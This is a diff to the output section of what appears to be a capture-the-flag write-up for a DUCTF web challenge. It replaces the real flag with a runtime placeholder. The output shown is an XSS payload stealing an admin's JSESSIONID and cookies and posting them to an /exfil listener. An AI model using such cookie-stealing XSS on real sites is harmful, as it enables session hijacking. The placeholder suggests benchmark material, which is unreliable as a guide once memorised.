@@ -114,9 +114,9 @@ Output:
 [+] XSS payload sent, waiting for admin interaction...
 172.18.0.2 - - [01/Jun/2025 13:33:44] "POST /exfil HTTP/1.1" 200 -
 [+] XSS payload executed, received data:
-[+] Flag:  DUCTF{1_th0ught_y0u_c0uldnt_st34l_th3m}
+[+] Flag:  DUCTF{__WPB_RUNTIME_FLAG_PLACEHOLDER__}
 [+] JSESSIONID:  DFEF73BAC6CB76DC912732F24C35AF8A
 [+] Data:  <!DOCTYPE html>
-<html lang=""start; JSESSIONID=DFEF73BAC6CB76DC912732F24C35AF8A; flag=DUCTF{1_th0ught_y0u_c0uldnt_st34l_th3m}; end=
+<html lang=""start; JSESSIONID=DFEF73BAC6CB76DC912732F24C35AF8A; flag=DUCTF{__WPB_RUNTIME_FLAG_PLACEHOLDER__}; end=
 [+] Admin interaction detected, shutting down server...
 ```
